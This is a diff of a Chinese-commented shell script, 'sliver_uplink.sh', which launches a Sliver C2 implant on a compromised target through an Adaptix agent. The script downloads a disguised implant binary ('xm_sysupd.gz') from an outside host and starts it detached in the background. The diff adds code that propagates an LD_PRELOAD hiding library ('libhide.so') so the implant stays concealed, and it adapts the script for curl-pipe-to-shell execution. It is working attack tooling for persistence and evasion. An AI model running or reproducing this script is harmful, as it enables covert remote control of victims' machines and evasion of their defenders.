@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_uplink.sh - 经 Adaptix agent 在目标机拉起 Sliver 植入体（HTTPS C2）
+# sliver_uplink.sh v1.4 - 经 Adaptix agent 在目标机拉起 Sliver 植入体（HTTPS C2）
 # 用法: sh sliver_uplink.sh [--url URL] [--bin PATH] [--dry-run]
 # 默认从 files.sweeper.channel 下载 gzip 版植入体（快）；curl/wget/python3 兜底。
 set -u
@@ -9,11 +9,22 @@ set -u
 if [ "${LDHIDE_BYPASS:-}" != 1 ]; then
     LDHIDE_BYPASS=1
     export LDHIDE_BYPASS
-    if [ -f "$0" ] && [ -r "$0" ]; then
+    # 只对带 #! 的脚本文件 re-exec（sh -s / curl|sh 时 $0 是解释器本身，re-exec 会把 ELF 当脚本解析）
+    if [ -f "$0" ] && [ -r "$0" ] && [ "$(head -c 2 "$0" 2>/dev/null)" = "#!" ]; then
         exec /bin/sh "$0" "$@"
     fi
 fi
 export LDHIDE_BYPASS=1
+
+# libhide 隐藏层（LD_PRELOAD）显式带下去：C2 会话 $LD_PRELOAD -> /etc/environment -> 固定路径
+PRELOAD="${LD_PRELOAD:-}"
+if [ -z "$PRELOAD" ]; then
+    PRELOAD=$(grep -h '^LD_PRELOAD=' /etc/environment 2>/dev/null | head -n 1 | cut -d= -f2-)
+fi
+if [ -z "$PRELOAD" ] && [ -f /usr/local/lib/libhide.so ]; then
+    PRELOAD=/usr/local/lib/libhide.so
+fi
+[ -n "$PRELOAD" ] && export LD_PRELOAD="$PRELOAD"
 
 
 URL="${SLIVER_UPLINK_URL:-https://files.sweeper.channel/f6acb851f0b4ad97184c68d4a2819777/xm_sysupd.gz}"
@@ -126,9 +137,9 @@ chmod 700 "$TMP" 2>/dev/null
 mv -f "$TMP" "$BIN" || { log "move-failed"; exit 1; }
 
 if command -v setsid >/dev/null 2>&1; then
-    setsid nohup "$BIN" >>"$LOG" 2>&1 </dev/null 7>&- &
+    setsid nohup env -u LDHIDE_BYPASS "$BIN" >>"$LOG" 2>&1 </dev/null 7>&- &
 else
-    nohup "$BIN" >>"$LOG" 2>&1 </dev/null 7>&- &
+    nohup env -u LDHIDE_BYPASS "$BIN" >>"$LOG" 2>&1 </dev/null 7>&- &
 fi
 sleep 3
 if _implant_running; then
